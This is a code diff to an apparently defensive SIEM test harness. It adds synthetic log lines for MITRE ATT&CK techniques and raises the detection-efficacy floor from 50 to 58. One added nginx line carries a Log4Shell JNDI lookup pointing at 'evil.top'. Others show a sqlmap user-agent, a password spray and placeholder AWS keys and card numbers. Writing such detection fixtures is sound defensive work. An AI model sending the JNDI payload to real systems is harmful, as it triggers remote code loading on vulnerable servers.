@@ -76,6 +76,19 @@ const SCENARIOS: Scenario[] = [
   { technique: "T1611", desc: "Privileged container / escape attempt", line: '{"kind":"Event","verb":"create","objectRef":{"resource":"pods","namespace":"default"},"user":{"username":"system:anonymous"},"requestObject":{"spec":{"containers":[{"securityContext":{"privileged":true}}],"hostPID":true}}}' },
   { technique: "T1621", desc: "MFA push bombing / repeated MFA denials", line: '{"time":"2026-07-02T11:21:00Z","category":"SignInLogs","properties":{"userPrincipalName":"jsmith@corp.com","resultType":"500121","resultDescription":"Authentication failed during strong authentication request - user denied MFA"}}' },
   { technique: "T1078", desc: "Login attempt on disabled account", line: "<13>Jul  2 11:22:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: former_employee Failure Reason: Account currently disabled Source Network Address: 203.0.113.7" },
+  // ── Batch 3 ────────────────────────────────────────────────────────────────
+  // Targets rules a static self-consistency audit flagged as possibly unable to
+  // match their own logic. Real log lines are the arbiter: a rule that fires
+  // here is fine regardless of what the static pass thought.
+  { technique: "T1190", desc: "CVE exploit attempt in web request", line: '<14>Jul  2 12:00:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:00:00 +0000] "GET /cgi-bin/test.cgi HTTP/1.1" 500 0 "CVE-2021-44228 exploit attempt ${jndi:ldap://evil.top/a}"' },
+  { technique: "T1552.001", desc: "Cloud API key exposed in log output", line: "<14>Jul  2 12:01:00 app01 deploy: ERROR config dump AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY" },
+  { technique: "T1530", desc: "Database bulk data extraction", line: "<14>Jul  2 12:02:00 db01 mysqld: Query SELECT * FROM customers LIMIT 500000 rows_sent=500000 user=app@10.0.0.55 duration=42.1s" },
+  { technique: "T1110.003", desc: "Service account password spray", line: "<13>Jul  2 12:03:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: svc_sql Failure Reason: Unknown user name or bad password Source Network Address: 203.0.113.7" },
+  { technique: "T1568.002", desc: "DGA domain lookup", line: "<14>Jul  2 12:04:00 dns01 named: client 10.0.0.55#41234: query: kjhg7f8s9d0fjq2m4nxz.com IN A + (10.0.0.53)" },
+  { technique: "T1213", desc: "PII exposed in application log", line: "<14>Jul  2 12:05:00 app01 billing: ERROR payment failed for customer ssn=123-45-6789 card=4111-1111-1111-1111 email=jsmith@corp.com" },
+  { technique: "T1071.001", desc: "Suspicious user-agent / tooling in web traffic", line: '<14>Jul  2 12:06:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:06:00 +0000] "GET /admin HTTP/1.1" 403 0 "-" "sqlmap/1.7#stable (https://sqlmap.org)"' },
+  { technique: "T1499", desc: "Application DoS / resource exhaustion", line: "<11>Jul  2 12:07:00 app01 kernel: TCP: out of memory -- consider tuning tcp_mem; possible SYN flooding on port 443. Sending cookies." },
+
   { technique: "T1556", desc: "VPN brute force / repeated auth failure", line: "<38>Jul  2 11:23:00 vpn01 openvpn: AUTH_FAILED user=contractor from 203.0.113.7:44210 reason=bad_password" },
 ];
 
@@ -121,7 +134,7 @@ const SCENARIOS: Scenario[] = [
 
   // Gate: this is a protection floor. Ratchet it up as coverage improves; never
   // let it fall. A SIEM that misses most of these is not protecting anyone.
-  const FLOOR = Number(process.env.EFFICACY_FLOOR ?? "50");
+  const FLOOR = Number(process.env.EFFICACY_FLOOR ?? "58");
   if (detected.length < FLOOR) {
     console.error(`\n❌ Detection efficacy ${detected.length}/${SCENARIOS.length} is below the required floor of ${FLOOR}`);
     process.exit(1);
